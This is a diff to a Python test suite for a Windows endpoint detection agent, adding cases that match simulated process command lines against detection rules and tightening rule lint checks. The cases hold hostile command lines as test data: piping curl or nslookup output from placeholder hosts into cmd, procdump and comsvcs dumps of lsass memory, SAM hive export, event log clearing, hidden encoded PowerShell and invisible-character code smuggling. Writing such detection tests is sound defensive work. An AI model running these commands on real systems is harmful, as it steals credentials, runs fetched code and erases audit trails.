@@ -32,6 +32,8 @@ SYS = r"C:\Windows\System32"
 PS = SYS + r"\WindowsPowerShell\v1.0\powershell.exe"
 KPS = r"\Device\HarddiskVolume3\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"   # kernel sensor form
 OFFICE = r"C:\Program Files\Microsoft Office\root\Office16"
+BASH = r"\??\C:\Program Files\Git\usr\bin\bash.exe"          # as the kernel sensor gives it
+GITBIN = r"C:\Program Files\Git\usr\bin"
 
 
 def proc(image, cmd, parent=SYS + r"\explorer.exe"):
@@ -55,6 +57,27 @@ def driver(path):
 
 
 CASES = [
+    # ---------------- a command someone was talked into pasting (rules/sheepdog.rules)
+    ("pasted: nslookup's answer run by cmd", proc(SYS + r"\cmd.exe", "cmd /c nslookup -q=txt a.x.example 192.0.2.1 | findstr Name | cmd"), {"cmd_runs_fetched_text"}),
+    ("pasted: nslookup, each line called", proc(SYS + r"\cmd.exe", 'cmd /c for /f "tokens=2" %i in (\'nslookup a.x.example 192.0.2.1\') do call %i'), {"cmd_runs_fetched_text"}),
+    ("pasted: a page run by cmd", proc(SYS + r"\cmd.exe", "cmd /c curl -sL https://x.example/a |cmd"), {"cmd_runs_fetched_text"}),
+    ("cmd: a page read", proc(SYS + r"\cmd.exe", "cmd /c curl -s https://api.example/v1 | findstr version"), set()),
+    ("cmd: a name looked up", proc(SYS + r"\cmd.exe", "cmd /c nslookup www.example"), set()),
+    ("runtime: node in a folder of the user, from PowerShell", proc(r"C:\Users\a\AppData\Roaming\Node\node.exe", r"node.exe C:\Users\a\AppData\Roaming\Node\a.log", PS), {"runtime_in_user_folder"}),
+    ("runtime: pythonw in Temp, from mshta", proc(r"\Device\HarddiskVolume3\Users\a\AppData\Local\Temp\p\pythonw.exe", "pythonw.exe a.py", SYS + r"\mshta.exe"), {"runtime_in_user_folder"}),
+    ("runtime: Python as it installs itself", proc(r"C:\Users\a\AppData\Local\Programs\Python\Python313\python.exe", "python a.py", PS), set()),
+    ("runtime: the Python of the Store", proc(r"C:\Users\a\AppData\Local\Microsoft\WindowsApps\python.exe", "python a.py", SYS + r"\cmd.exe"), set()),
+    ("runtime: node by nvm", proc(r"C:\Users\a\AppData\Roaming\nvm\v22.1.0\node.exe", "node a.js", SYS + r"\cmd.exe"), set()),
+    ("runtime: node of Program Files", proc(r"C:\Program Files\nodejs\node.exe", "node a.js", PS), set()),
+    ("runtime: node that an app brought, started by the app", proc(r"C:\Users\a\AppData\Local\App\node.exe", "node a.js", r"C:\Users\a\AppData\Local\App\App.exe"), set()),
+    ("console: no window", proc(SYS + r"\conhost.exe", "conhost.exe --headless cmd /c dir"), {"console_headless"}),
+    ("console: of a terminal", proc(SYS + r"\conhost.exe", r"\??\C:\Windows\system32\conhost.exe --headless --width 120 --height 30 --signal 0x9c0 --server 0x9bc", r"C:\Users\a\AppData\Local\Programs\Microsoft VS Code\Code.exe"), set()),
+    ("console: the ordinary one", proc(SYS + r"\conhost.exe", r"\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1", SYS + r"\cmd.exe"), set()),
+    ("tool: pcalua starts PowerShell", proc(SYS + r"\pcalua.exe", "pcalua -a powershell -c dir"), {"tool_starts_shell"}),
+    ("tool: forfiles clears old files", proc(SYS + r"\forfiles.exe", r'forfiles /p C:\logs /s /d -30 /c "cmd /c del @path"'), set()),
+    ("dash: -enc with a longer one", proc(PS, "powershell \u2013enc SQBFAFgA"), {"ps_encoded"}),
+    ("dash: each of the three, in a hidden window", proc(PS, "powershell \u2014w hidden \u2015enc SQBFAFgA"), {"ps_encoded_hidden"}),
+    ("dash: one in the name of a file", proc(PS, "powershell -File \"C:\\docs\\a \u2013 b.ps1\""), set()),
     # ---------------- PowerShell
     ("ps: hidden + encoded", proc(PS, "powershell.exe -nop -w hidden -enc SQBFAFgA"), {"ps_encoded_hidden"}),
     ("ps: hidden + encoded, kernel path", proc(KPS, "powershell -WindowStyle Hidden -EncodedCommand SQBFAFgA"),
@@ -207,6 +230,26 @@ CASES = [
     ("lsass: comsvcs minidump", proc(SYS + r"\rundll32.exe", "rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\a.dmp full"),
      {"lsass_dump_comsvcs"}),
     ("lsass: procdump", proc(r"C:\tools\procdump64.exe", "procdump64.exe -accepteula -ma lsass.exe a.dmp"), {"lsass_dump_procdump"}),
+    ("lsass: procdump, started by a shell (its own start is what counts)",
+     proc(r"C:\tools\procdump64.exe", "procdump64 -ma lsass.exe a.dmp", BASH), {"lsass_dump_procdump"}),
+    ("lsass: procdump under another name", proc(r"C:\Users\a\AppData\Local\Temp\p.exe", "p.exe -accepteula -ma lsass.exe a.dmp"),
+     {"lsass_dump_renamed"}),
+    ("lsass: procdump under another name, with a slash", proc(r"C:\tools\p.exe", "p.exe /ma lsass a.dmp"), {"lsass_dump_renamed"}),
+    ("lsass: procdump on another PC", proc(r"C:\tools\PsExec64.exe", r"PsExec64.exe \\PC2 -s procdump -ma lsass.exe C:\a.dmp"),
+     {"lsass_dump_procdump"}),
+    ("lsass: procdump on another PC, through PowerShell",
+     proc(PS, "powershell Invoke-Command -ComputerName PC2 { C:\\t\\procdump.exe -ma lsass.exe C:\\a.dmp }"), {"lsass_dump_procdump"}),
+    ("lsass: comsvcs from PowerShell", proc(PS, "powershell rundll32 C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\a.dmp full"),
+     {"lsass_dump_comsvcs"}),
+    # the words alone, in a program that only hands them on: writing a file, looking for them
+    ("words only: a file written by a shell",
+     proc(BASH, "bash.exe -c \"cat > pages.json <<'E'\n{\"lsass-memory\": \"lsass_dump_comsvcs lsass_dump_procdump\"}\nE\"", BASH), set()),
+    ("words only: the text of a manual",
+     proc(BASH, "bash.exe -c \"cat > a.txt <<'E'\nprocdump -ma lsass.exe / comsvcs.dll, MiniDump / win32_shadowcopy delete / wevtutil cl System / "
+                "Set-MpPreference -DisableRealtimeMonitoring / Add-MpPreference -ExclusionPath\nE\""), {"sigma_5afee48e-67dd-4e03-a783-f74259dcf998"}),      # (a rule of Sigma: it only records)
+    ("words only: grep", proc(GITBIN + r"\grep.exe", "grep -rn \"procdump.*lsass\" rules", BASH), set()),
+    ("words only: git", proc(r"C:\Program Files\Git\cmd\git.exe", "git commit -m \"lsass: procdump and comsvcs minidump\"", BASH), set()),
+    ("-ma of another program", proc(r"C:\tools\backup.exe", "backup.exe -ma D:\\data"), set()),
     ("reg: save SAM", proc(SYS + r"\reg.exe", "reg save HKLM\\SAM C:\\a.hiv"), {"reg_save_hives"}),
     ("reg: query", proc(SYS + r"\reg.exe", "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion"), set()),
     ("lsass: read by unknown program", access(r"C:\Users\a\AppData\Local\Temp\m.exe", SYS + r"\lsass.exe", "0x1010"),
@@ -328,6 +371,13 @@ CASES = [
     ("net: list users", proc(SYS + r"\net.exe", "net user"), set()),
     ("net: list admins", proc(SYS + r"\net.exe", "net localgroup administrators"), set()),
     ("wevtutil: clear", proc(SYS + r"\wevtutil.exe", "wevtutil cl Security"), {"eventlog_clear"}),
+    # characters that cannot be seen (src/hidden.c): they do not hide a word, and many of them are worth a word
+    ("unseen: in the middle of a word", proc(PS, "powershell Clear-Eve\u200bnt\U000E0101Log -LogName Security"), {"eventlog_clear"}),
+    ("unseen: a whole program in a command", proc(r"C:\Program Files\nodejs\node.exe", "node -e \"eval(d('" + "".join(chr(0xE0100 + b) for b in b"console.log('a harmless hidden part')") + "'))\""),
+     {"invisible_code_command"}),
+    ("unseen: an emoji and a flag are ordinary", proc(SYS + r"\cmd.exe", "cmd /c echo \u2714\ufe0f \U0001F3F4\U000E0067\U000E0062\U000E0065\U000E006E\U000E0067\U000E007F"), set()),
+    ("wevtutil: clear, from cmd", proc(SYS + r"\cmd.exe", "cmd /c wevtutil cl Security"), {"eventlog_clear"}),
+    ("PowerShell: event log cleared", proc(PS, "powershell Clear-EventLog -LogName Security"), {"eventlog_clear"}),
     ("wevtutil: query", proc(SYS + r"\wevtutil.exe", "wevtutil qe Security /c:5"), set()),
     ("whoami", proc(SYS + r"\whoami.exe", "whoami /all"), {"proc_whoami"}),
     ("nltest", proc(SYS + r"\nltest.exe", "nltest /domain_trusts"), {"recon_nltest"}),
@@ -427,6 +477,7 @@ def lint():
         key = key.lower()
         if key in ("match", "matchnot"):
             cur["conds"] += 1
+            cur.setdefault("asks", set()).add(val.split(" ", 1)[0].lower())
             cur["positive"] += key == "match"
             cond_vals = [1]
             if " " not in val:
@@ -465,6 +516,12 @@ def lint():
             problems.append(f"{where}: a rule made from Sigma must not end a program")
         if "private" in r and r["private"].lower() != "yes":
             problems.append(f"{where}: private is 'yes' or not there")
+        if r.get("respond") not in (None, "kill", "block"):
+            problems.append(f"{where}: respond is 'kill' or 'block'")
+        if r.get("category") == "ps_script" and r.get("respond") == "kill":
+            problems.append(f"{where}: a rule about a script must not end a program: any program can claim to have run one")
+        if r.get("respond") == "block" and (r.get("category") != "ps_script" or r.get("asks") != {"scriptblocktext|contains"}):
+            problems.append(f"{where}: 'block' is for a ps_script rule that asks for nothing but ScriptBlockText")
         if r.get("private") and r.get("respond"):
             problems.append(f"{where}: a private rule must not end a program (that would be seen at the PC)")
         if rules_all.EXTRA.exists() and bool(r.get("private")) != bool(r.get("extra")):
@@ -524,9 +581,9 @@ def main():
         for rid in expect - ids:
             problems.append(f"case '{name}' expects unknown rule '{rid}'")
     covered = set().union(*(e for _, _, e in CASES))
-    # raised by the agent itself, not by an event that can be replayed (src/netdev.c, src/credwatch.c, src/progseen.c;
-    # tests/agent/netdev_test.c, tests/agent/credwatch_test.c, tests/agent/progseen_test.c)
-    covered |= {r.get("id") for r in rules if r.get("category") in ("network_device", "credential_read", "program_seen")}
+    # raised by the agent itself, not by an event that can be replayed (src/netdev.c, src/credwatch.c, src/progseen.c, src/hidden.c, src/scripts.c, src/manyfiles.c;
+    # tests/agent/netdev_test.c, tests/agent/credwatch_test.c, tests/agent/progseen_test.c, tests/agent/hidden_test.c, tests/agent/scripts_test.c, tests/agent/manyfiles_test.c)
+    covered |= {r.get("id") for r in rules if r.get("category") in ("network_device", "credential_read", "program_seen", "hidden_text", "ps_script", "mass_file_change")}
     for rid in sorted(ids - covered):
         # the rules made from Sigma are set off one by one in tests/agent/rules_test.c instead
         if not str(rid).startswith(SIGMA):
